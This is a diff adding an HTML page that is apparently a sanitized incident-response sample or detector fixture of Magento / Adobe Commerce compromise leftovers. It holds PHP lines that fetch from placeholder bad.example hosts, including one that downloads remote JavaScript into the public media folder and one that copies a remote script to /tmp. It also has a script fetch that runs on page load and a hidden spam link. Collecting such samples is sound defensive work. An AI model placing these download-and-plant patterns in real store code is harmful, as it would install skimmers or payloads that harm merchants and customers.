@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR: Magento / Adobe Commerce remote I/O leftovers</title></head>
+<body>
+<pre>
+// app/etc/env.php backup + Mage ObjectManager leftovers (sanitized)
+<?php
+$client = new Zend_Http_Client();
+$client->setUri("https://m2-zend.bad.example/z");
+ObjectManager::get("https://m2-om.bad.example/o");
+Mage::getModel("core/file")->load("https://m2-mage.bad.example/m");
+$guzzle = new \GuzzleHttp\Client();
+$guzzle->get("https://m2-guzzle.bad.example/g");
+$guzzle->request("GET", "https://m2-guzzle-req.bad.example/r");
+$ch = curl_init();
+curl_setopt_array($ch, [CURLOPT_URL => "https://m2-curlarr.bad.example/c"]);
+// app/etc/env.php https://m2-env.bad.example/e
+$l = new \Laminas\Http\Client();
+$l->setUri("https://m2-laminas.bad.example/l");
+file_put_contents("/var/www/pub/media/x.js", file_get_contents("https://m2-media.bad.example/m.js"));
+copy("https://m2-copy.bad.example/c.js", "/tmp/c.js");
+?>
+</pre>
+<script>
+fetch("https://m2-fetch.bad.example/f.js");
+</script>
+<div style="display:none" class="magento-footer">
+<a href="https://m2-hidden.bad.example/h">seo</a>
+</div>
+</body>
+</html>
